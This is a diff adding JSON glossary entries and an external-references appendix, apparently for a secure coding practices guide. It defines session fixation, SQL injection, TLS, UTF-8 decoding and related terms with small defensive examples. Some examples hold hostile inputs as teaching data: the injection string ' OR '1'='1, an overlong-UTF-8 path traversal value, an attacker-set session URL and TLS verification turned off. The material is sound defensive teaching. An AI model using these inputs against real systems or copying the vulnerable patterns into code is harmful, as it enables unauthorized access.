+     "html": "<p>An attack in which the attacker makes the victim use a session identifier the attacker already knows. The defence is to issue a new identifier when privileges change, e.g. at login.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>1. Attacker sends  https://bank.example/?sid=ATTACKER123\n2. Victim logs in; the app keeps sid=ATTACKER123\n3. Attacker uses sid=ATTACKER123 and is logged in as the victim\nFix: discard the old session and create a new id at login.</code></pre></div>",
+     "match": [],
+     "extended": true
+    },
+    {
+     "slug": "session-identifier",
+     "name": "Session identifier",
+     "html": "<p>A value sent by the client with every request so the server can recognise an ongoing session. Anyone holding it can act as that user, so it must be unguessable and kept secret.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Good:  Set-Cookie: sid=9f3a...(128 random bits); Secure; HttpOnly; SameSite=Lax\nBad:   https://shop.example/account?sid=1234   (ends up in logs, history, Referer)</code></pre></div>",
+     "match": [
+      "session (?:identifiers?|tokens?)"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-inactivity-timeout",
+     "name": "Session inactivity timeout",
+     "html": "<p>The idle time after which a session is ended automatically. It limits the window in which a walk-away or stolen session can be abused. An absolute timeout is a separate limit that applies even to active sessions.</p><div class=\"ex\"><span class=\"exl\">Example</span>Banking or admin console: 2&ndash;5 minutes idle. Low-risk site: 15&ndash;30 minutes idle. Every request resets the idle timer; independently, force a new login after e.g. 8 hours.</div>",
+     "match": [
+      "session inactivity(?: timeout)?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-management",
+     "name": "Session management",
+     "html": "<p>A set of controls that help ensure web applications handle HTTP sessions in a secure manner.</p><p>Do not expose session identifiers in URLs, error messages or logs. Session identifiers should only be located in the HTTP cookie header. For example, do not pass session identifiers as GET parameters</p>",
+     "match": [
+      "Session management(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "sql-injection",
+     "name": "SQL injection",
+     "html": "<p>Hazardous input that changes the structure of a database query because it was concatenated into the SQL text.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Vulnerable:  \"SELECT * FROM users WHERE name = '\" + name + \"'\"\n              name = ' OR '1'='1   -&gt;  returns every user\n\nSafe:        cursor.execute(\"SELECT * FROM users WHERE name = %s\", (name,))</code></pre></div>",
+     "match": [
+      "SQL(?: injection)?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "stack-trace",
+     "name": "Stack trace",
+     "html": "<p>The list of function calls shown when a program crashes. Useful to developers, but it reveals class names, file paths, library versions and sometimes SQL to an attacker.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>User sees:   \"Something went wrong. Reference: 7F3A-91\"\nLog contains: 7F3A-91  NullPointerException at com.shop.Dao.find(Dao.java:88) ...</code></pre></div>",
+     "match": [
+      "stack trace"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "state-data",
+     "name": "State data",
+     "html": "<p>When data or parameters are used, by the application or server, to emulate a persistent connection or track a client's status across a multi-request process or transaction.</p>",
+     "match": [
+      "State data(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "stored-procedures",
+     "name": "Stored procedures",
+     "html": "<p>Named routines kept in the database. The application is granted permission to run them but no direct permission on the tables.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>GRANT EXECUTE ON get_order TO app_user;     -- app_user has no SELECT on orders\nCALL get_order(?);</code></pre>Caveat: a procedure that builds SQL strings internally is still injectable.</div>",
+     "match": [
+      "stored procedures?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "strongly-typed",
+     "name": "Strongly typed",
+     "html": "<p>Binding a value as a specific data type so anything that does not fit that type is rejected instead of being interpreted.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>stmt.setInt(1, id);   // \"1 OR 1=1\" cannot be bound as an integer -&gt; error, not query</code></pre></div>",
+     "match": [
+      "strongly typed"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "system",
+     "name": "System",
+     "html": "<p>A generic term covering the operating systems, web server, application frameworks and related infrastructure.</p>",
+     "match": []
+    },
+    {
+     "slug": "system-configuration",
+     "name": "System configuration",
+     "html": "<p>A set of controls that help ensure the infrastructure components supporting the software are deployed securely.</p>",
+     "match": [
+      "System configuration(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "threat-agent",
+     "name": "Threat Agent",
+     "html": "<p>Any entity which may have a negative impact on the system. This may be a malicious user who wants to compromise the system's security controls; however, it could also be an accidental misuse of the system or a more physical threat like fire or flood.</p>",
+     "match": [
+      "Threat Agent(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "tls",
+     "name": "TLS",
+     "html": "<p>Transport Layer Security, the protocol behind HTTPS (successor of SSL). It encrypts the connection and proves the server&rsquo;s identity with a certificate.</p><div class=\"ex\"><span class=\"exl\">Example</span>Allow TLS 1.2 and 1.3 only. The certificate must be unexpired and match the host name &mdash; a certificate for <code>www.example.com</code> served on <code>api.example.com</code> is an error. Code such as <code>requests.get(url, verify=False)</code> silently defeats TLS.</div>",
+     "match": [
+      "TLS"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "transaction",
+     "name": "Transaction",
+     "html": "<p>A business operation with real consequences, such as a payment, transfer or order. In databases the word also means a group of statements that either all succeed or all fail together.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Business:  transfer 500 EUR from account A to account B\nDatabase:  BEGIN; UPDATE acct SET bal=bal-500 WHERE id=A;\n           UPDATE acct SET bal=bal+500 WHERE id=B; COMMIT;</code></pre>High-value transactions deserve stronger controls: re-authentication, Multi-Factor Authentication, per-request tokens and limits on how many can be made per period.</div>",
+     "match": [
+      "transactions?",
+      "transactional"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "trust-boundaries",
+     "name": "Trust boundaries",
+     "html": "<p>Typically a trust boundary constitutes the components of the system under your direct control. All connections and data from systems outside of your direct control, including all clients and systems managed by other parties, should be consider untrusted and be validated at the boundary before allowing further system interaction.</p>",
+     "match": [
+      "Trust boundaries(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "trusted-system",
+     "name": "Trusted system",
+     "html": "<p>A system under your direct control &mdash; normally the server &mdash; where a check cannot be bypassed by the person using the application.</p><div class=\"ex\"><span class=\"exl\">Example</span>A <code>required</code> attribute or a JavaScript length check in the browser is only convenience. An attacker can skip the page and send the request straight to the server with <code>curl</code>, so the server must repeat every check.</div>",
+     "match": [
+      "trusted systems?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "untrusted-sources",
+     "name": "Untrusted sources",
+     "html": "<p>Any origin of data that lies outside your trust boundary or that you do not fully control. Everything from an untrusted source must be validated before use &mdash; and \"untrusted\" is wider than \"the user\".</p><div class=\"ex\"><span class=\"exl\">Example</span><b>Trusted:</b> constants in your own code. <b>Untrusted:</b> form fields, query strings, cookies, HTTP headers, uploaded files, data read back from a database or message queue, responses from third-party APIs, and values arriving through redirects.</div>",
+     "match": [
+      "un-?trusted(?: sources?| data)?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "utf-8",
+     "name": "UTF-8",
+     "html": "<p>A variable-length encoding of Unicode that is backward compatible with ASCII and is the usual choice for every input and output of a modern application.</p><div class=\"ex\"><span class=\"exl\">Example</span>Some decoders once accepted \"overlong\" sequences: <code>%C0%AF</code> decodes to <code>/</code> but is invalid UTF-8. A filter that blocked <code>../</code> before decoding let <code>..%C0%AF</code> through &mdash; hence: decode first, validate afterwards.</div>",
+     "match": [
+      "UTF-8"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "vulnerability",
+     "name": "Vulnerability",
+     "html": "<p>A weakness that makes the system susceptible to attack or damage.</p>",
+     "match": [
+      "Vulnerability(?:s|es)?",
+      "vulnerabilities"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "appendix-c",
+   "letter": "C",
+   "nav": "External references",
+   "title": "Appendix C: External References",
+   "kind": "html",
+   "html": "<h3 id=\"cited-references\">Cited References</h3> <ul> <li>SANS CIS Controls version 8</li> </ul> <blockquote> <p><a href=\"https://www.sans.org/blog/cis-controls-v8/\">https://www.sans.org/blog/cis-controls-v8/</a></p> </blockquote> <ul> <li>Web Application Security Consortium</li> </ul> <blockquote> <p><a href=\"http://www.webappsec.org/\">http://www.webappsec.org/</a></p> </blockquote> <ul> <li>Common Weakness Enumeration (CWE)</li> </ul> <blockquote> <p><a href=\"https://cwe.mitre.org/\">https://cwe.mitre.org/</a></p> </blockquote> <ul> <li>CERT Secure Coding</li> </ul> <blockquote> <p><a href=\"http://www.cert.org/secure-coding/\">http://www.cert.org/secure-coding/</a></p> </blockquote> <ul> <li>MSDN Security Developer Center</li> </ul> <blockquote> <p><a href=\"http://msdn.microsoft.com/en-us/security/default.aspx\">http://msdn.microsoft.com/en-us/security/default.aspx</a></p> </blockquote> <h3 id=\"security-advisory-sites\">Security Advisory Sites</h3> <p>Useful resources to check for known vulnerabilities against supporting infrastructure and frameworks</p> <blockquote> <p>Secunia Citrix Vulnerability List:</p> </blockquote> <ul> <li><a href=\"https://www.flexera.com/products/software-vulnerability-research/secunia-research\">https://www.flexera.com/products/software-vulnerability-research/secunia-research</a></li> </ul> <blockquote> <p>Common Vulnerability Enumeration:</p> </blockquote> <ul> <li><a href=\"https://www.cve.org/\">https://www.cve.org/</a></li> </ul>"
+  }
+ ]
+}
